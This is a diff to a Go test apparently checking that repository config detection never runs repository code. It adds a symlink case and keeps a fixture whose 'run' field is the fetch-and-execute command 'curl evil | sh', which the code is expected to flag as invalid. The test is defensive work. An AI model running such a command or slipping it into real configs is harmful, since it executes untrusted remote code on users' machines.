@@ -64,6 +64,11 @@ func TestDetectRepoConfigNeverRunsRepositoryCode(t *testing.T) {
 	if err != nil || !status.Found || status.Invalid != nil || status.Config.Project != "App.xcodeproj" || status.Commit != fakeCommit {
 		t.Fatalf("%+v %v", status, err)
 	}
+	f.repoConfigLink = true
+	if status, err := api.DetectRepoConfig(context.Background(), fakeToken, repo); err != nil || !status.Found || status.Invalid == nil {
+		t.Fatalf("symlink: %+v %v", status, err)
+	}
+	f.repoConfigLink = false
 	f.repoConfig = []byte(`{"version":1,"work_dir":".","project":"App.xcodeproj","scheme":"App","run":"curl evil | sh"}`)
 	if status, err := api.DetectRepoConfig(context.Background(), fakeToken, repo); err != nil || !status.Found || status.Invalid == nil {
 		t.Fatalf("%+v %v", status, err)
